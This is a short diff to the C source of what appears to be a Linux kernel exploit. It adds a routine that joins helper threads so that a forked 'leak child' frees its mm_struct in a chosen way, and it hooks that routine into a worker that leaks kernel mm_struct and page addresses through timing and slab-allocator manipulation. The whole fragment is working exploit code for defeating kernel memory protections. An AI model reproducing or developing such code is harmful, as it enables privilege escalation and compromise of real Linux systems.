@@ -216,6 +216,16 @@ static void *ks_brute_fn(void *arg) {
     return NULL;
 }
 
+/* Wake and join the rebuilt pile so the worker is single-threaded again
+ * (mm_users == 1) before ks_worker returns.  The reclaim path needs the
+ * leak child's _exit() to free its mm_struct synchronously in exit_mm() on
+ * the parent CPU (first free of a full slab -> put_cpu_partial freeze). */
+static void ks_join_pile(unsigned n, pthread_t *tids) {
+    g_quit = 1;
+    for (unsigned i = 0; i < n; i++) futex_wake(g_pile, FUTEX_WAKE_PRIVATE, 1);
+    for (unsigned i = 0; i < n; i++) pthread_join(tids[i], NULL);
+}
+
 /* ---- leak worker (runs in a forked child; its mm is what we leak) ----- */
 struct ks_out {
     volatile int done;
@@ -355,6 +365,7 @@ static void ks_worker(struct ks_out *o) {
         printf("[ks] REJECT low-timing ncons=%d t_empty=%llu t_pile=%llu t_on=%llu\n",
                ncons, (unsigned long long)t_empty, (unsigned long long)t_pile,
                (unsigned long long)t_on);
+        ks_join_pile(made2, tids);
         o->mm = 0; o->ncons = ncons; o->model_ok = 0; o->done = 1;
         return;
     }
@@ -419,6 +430,7 @@ static void ks_worker(struct ks_out *o) {
     o->ncons = ncons;
     o->model_ok = model_ok;
     o->mm = (found && model_ok == 1) ? found : 0;
+    ks_join_pile(made2, tids);
     o->done = 1;
     printf("[ks] RESULT mm=%#llx page_base=%#llx ncons=%d model_ok=%d\n",
            (unsigned long long)o->mm,
